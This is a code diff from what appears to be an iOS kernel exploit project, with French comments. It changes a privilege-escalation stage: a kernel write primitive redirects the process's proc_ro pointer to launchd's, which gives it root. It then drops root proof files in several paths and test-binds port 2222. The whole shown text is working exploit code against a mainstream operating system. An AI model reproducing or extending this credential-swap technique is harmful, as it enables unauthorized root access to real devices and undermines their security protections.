@@ -2465,72 +2465,86 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 @"S42_TGT pid=%d ok=%d proc=%#llx sig=%d ops=%d", tpid,
                 ok, dp, sig, s42]];
 
-            // ---------- uid0 : patch direct du ucred ----------
+            // ---------- uid0 : swap proc_ro vers launchd ----------
+            // v263: ucred est ZONE_RO, ecrire dedans echoue (v262 confirme).
+            // Au lieu de patcher le ucred, on redirige proc+0x18 vers le
+            // proc_ro de launchd (uid=0).  sWb fonctionne deja sur les
+            // adresses proc (confirme par les ecritures sigact/sigmask).
             if (trampUid0 && ok && dp) {
-                uint64_t proRoRaw = 0, ucRaw = 0;
-                uint64_t proRo = 0, uc = 0;
-                KRWStatus rRo = sR(dp + 0x18, &proRoRaw, 8);
-                s42++;
-                if (rRo == KRWStatusOK) proRo = dec39(proRoRaw);
-
-                int rCr = -1;
-                if (safe(proRo)) {
-                    rCr = sR(proRo + 0x30, &ucRaw, 8);
-                    s42++;
-                    if (rCr == KRWStatusOK) uc = dec39(ucRaw);
-                }
-
-                uint64_t uidPair = 0xDEADBEEFDEADBEEF;
-                uint64_t svPair = 0xDEADBEEFDEADBEEF;
-                if (safe(uc)) {
-                    sR(uc + 0x18, &uidPair, 8); s42++;
-                    sR(uc + 0x20, &svPair, 8);  s42++;
-                }
-                uint32_t curUid  = (uint32_t)(uidPair & 0xFFFFFFFF);
-                uint32_t curRuid = (uint32_t)(uidPair >> 32);
-                uint32_t curSvuid = (uint32_t)(svPair & 0xFFFFFFFF);
+                uint64_t myRoRaw = 0;
+                sR(dp + 0x18, &myRoRaw, 8); s42++;
 
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S42_UID0_AVANT proc_ro=%#llx ucred=%#llx "
-                    @"uid=%u ruid=%u svuid=%u ops=%d",
-                    proRo, uc, curUid, curRuid, curSvuid, s42]];
+                    @"S42_UID0_AVANT proc=%#llx my_proc_ro=%#llx "
+                    @"launchd_proc_ro=%#llx uid=%u ops=%d",
+                    dp, myRoRaw, launchdProcRo,
+                    (unsigned int)getuid(), s42]];
 
-                int w1 = -1, w2 = -1;
-                if (safe(uc)) {
-                    // v248 : utiliser une valeur composée (RUID << 32 | 0) pour
-                    // eviter le residu ANE 0x271d4.
-                    uint64_t valUid = ((uint64_t)curRuid << 32);
-                    w1 = sW(uc + 0x18, valUid); s42++;
-                    uint32_t svKeep = (uint32_t)(svPair >> 32);
-                    uint64_t svNew  = (uint64_t)svKeep << 32;
-                    w2 = sW(uc + 0x20, svNew); s42++;
+                int wSwap = -99;
+                if (launchdProcRo && launchdProcRo != myRoRaw) {
+                    wSwap = sWb(dp + 0x18, launchdProcRo);
+                    s42++;
                 }
-
-                uint64_t chk = 0xDEADBEEF;
-                if (safe(uc)) { sR(uc + 0x18, &chk, 8); s42++; }
 
                 uid_t nowUid  = getuid();
                 uid_t nowEuid = geteuid();
+                uid_t nowGid  = getgid();
 
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S42_UID0_APRES w18=%d w20=%d readback=%#llx "
-                    @"getuid=%u geteuid=%u ops=%d",
-                    w1, w2, chk, (unsigned int)nowUid, (unsigned int)nowEuid, s42]];
+                    @"S42_UID0_APRES swap=%d getuid=%u geteuid=%u "
+                    @"getgid=%u ops=%d",
+                    wSwap, (unsigned int)nowUid, (unsigned int)nowEuid,
+                    (unsigned int)nowGid, s42]];
 
                 if (nowUid == 0 || nowEuid == 0) {
-                    int fd = open("/var/tmp/T_uid0",
-                                  O_WRONLY|O_CREAT|O_TRUNC, 0644);
-                    if (fd >= 0) {
-                        char buf[128];
-                        int n = snprintf(buf, sizeof(buf),
-                            "=== TERMINUS ROOT ===\nuid=%u euid=%u pid=%d\n",
-                            (unsigned int)nowUid, (unsigned int)nowEuid, getpid());
-                        if (n > 0) write(fd, buf, (size_t)n);
-                        close(fd);
+                    [self writeRunLog:@"S42_UID0_ROOT === ROOT ACHIEVED ==="];
+                    const char *proofs[] = {
+                        "/var/tmp/T_uid0",
+                        "/private/var/mobile/T",
+                        "/tmp/T_root",
+                        NULL
+                    };
+                    for (int i = 0; proofs[i]; i++) {
+                        int fd = open(proofs[i],
+                                      O_WRONLY|O_CREAT|O_TRUNC, 0644);
+                        int err = errno;
+                        if (fd >= 0) {
+                            char buf[256];
+                            int n = snprintf(buf, sizeof(buf),
+                                "=== TERMINUS ROOT ===\n"
+                                "uid=%u euid=%u gid=%u pid=%d\n"
+                                "path=%s\n",
+                                (unsigned int)nowUid, (unsigned int)nowEuid,
+                                (unsigned int)nowGid, getpid(), proofs[i]);
+                            if (n > 0) write(fd, buf, (size_t)n);
+                            close(fd);
+                        }
+                        int exists = access(proofs[i], F_OK) == 0;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S42_UID0_PROOF path=%s fd=%d errno=%d exists=%d",
+                            proofs[i], fd, err, exists]];
                     }
-                    int proofOk = access("/var/tmp/T_uid0", F_OK) == 0;
+
+                    int sock = socket(AF_INET, SOCK_STREAM, 0);
+                    if (sock >= 0) {
+                        struct sockaddr_in addr = {0};
+                        addr.sin_family = AF_INET;
+                        addr.sin_port = htons(2222);
+                        addr.sin_addr.s_addr = INADDR_ANY;
+                        int bnd = bind(sock, (struct sockaddr *)&addr,
+                                       sizeof(addr));
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S42_UID0_PORT2222 bind=%d errno=%d",
+                            bnd, errno]];
+                        close(sock);
+                    }
+                }
+
+                if (nowUid != 0 && nowEuid != 0) {
+                    sWb(dp + 0x18, myRoRaw); s42++;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S42_UID0_PROOF fd=%d exists=%d", fd, proofOk]];
+                        @"S42_UID0_RESTORE getuid=%u",
+                        (unsigned int)getuid()]];
                 }
 
                 ok = NO;
